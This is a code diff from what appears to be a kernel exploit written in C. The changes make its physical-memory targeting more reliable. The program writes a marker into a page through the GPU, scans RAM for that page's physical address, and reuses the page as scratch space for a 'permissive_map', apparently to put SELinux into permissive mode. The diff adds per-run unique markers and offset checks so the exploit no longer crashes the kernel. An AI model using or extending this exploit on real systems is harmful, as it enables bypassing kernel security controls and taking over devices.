@@ -2242,7 +2242,16 @@ int main(int argc, char **argv)
              * marker into a C page via the GPU, find its physical address by
              * scanning RAM, then use that page as the ebitmap scratch. */
             {
-                uint64_t marker = 0xDEADBEEFCAFEBABEull;
+                /* Unique per-attempt marker: never reuse a constant across runs
+                 * (stale markers left in previously-freed pages caused the
+                 * scanner to pick an unowned physical page for permissive_map,
+                 * which the kernel later overwrote with string data -> panic). */
+                struct { long s, us; } mtv;
+                gettimeofday((void *)&mtv, NULL);
+                uint64_t marker = 0xA5B6C70000000000ull
+                    ^ ((uint64_t)mtv.us << 24)
+                    ^ ((uint64_t)(mtv.s & 0xffffff) << 8)
+                    ^ ((uint64_t)(getpid() & 0xff) ^ (uint64_t)(a + 1));
                 struct pair mj[1];
                 mj[0].addr = drain_va + 19999ull * 0x1000ull + 0x800ull;
                 mj[0].val = marker;
@@ -2265,11 +2274,19 @@ int main(int argc, char **argv)
                         if (send_thrash()) break;
                         uint64_t hits[8];
                         int nh = window_scan(mneedle, 8, hits, 8);
-                        if (nh > 0) marker_phys = base + hits[0];
+                        for (int hi = 0; hi < nh && hi < 8; hi++) {
+                            uint64_t cand = base + hits[hi];
+                            /* Must land at the exact +0x800 in-page offset we wrote. */
+                            if ((cand & 0xfffull) == 0x800ull && cand > 0x800ull) {
+                                marker_phys = cand;
+                                break;
+                            }
+                        }
                     }
                 }
                 if (!marker_phys) {
-                    printf("[-] a%d: marker not found in RAM\n", a);
+                    printf("[-] a%d: unique marker not found at +0x800, skip safely\n", a);
+                    log_sync();
                     goto next;
                 }
                 uint64_t scratch_phys = marker_phys - 0x800ull;
